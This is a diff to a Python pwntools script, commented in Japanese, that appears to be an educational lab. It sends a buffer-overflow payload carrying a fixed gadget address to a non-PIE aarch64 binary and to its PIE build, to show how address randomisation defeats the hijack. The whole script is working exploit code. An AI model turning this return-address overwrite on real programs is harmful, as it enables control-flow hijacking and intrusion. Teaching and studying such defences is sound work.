@@ -11,13 +11,13 @@ def run_level2_contrast() -> bool:
     hello_aarch64 は No PIE なので、ASLR が有効でも .text のアドレスは固定。
     同じペイロードを PIE 版（hello_aarch64_pie）に撃つと、ベースが毎回変わるので届かない。
     """
-    fixed = ELF("./hello_aarch64", checksec=False).symbols["gadget_exec_cmd"]
+    fixed = ELF("./hello_aarch64", checksec=False).symbols["gadget_exec_cmd_lv2"]
     payload = b"A" * OFFSET + p64(fixed)
     log.info(f"固定アドレス {fixed:#x} を両方に撃つ")
 
     def shoot(binary, tries=1):
         """固定アドレスを1回撃つ。qemu 越しは遅いので、タイムアウト殺し（-9）はやり直す。"""
-        st, out = None, b""
+        st, out = None, ""
         for _ in range(tries):
             io = process(binary, aslr=True)
             io.sendline(payload)
@@ -30,7 +30,7 @@ def run_level2_contrast() -> bool:
         return st, out
 
     st, out = shoot("./hello_aarch64")
-    ok_no_pie = "PWNED_AARCH64" in out
+    ok_no_pie = "PWNED_AARCH64_LV2" in out
     log.info(f"no-pie: exit={st} 乗っ取り={'成功' if ok_no_pie else '失敗'}")
 
     # 固定アドレスは PIE ベースと無関係なので SIGSEGV で死ぬ。qemu 越しの遅さで
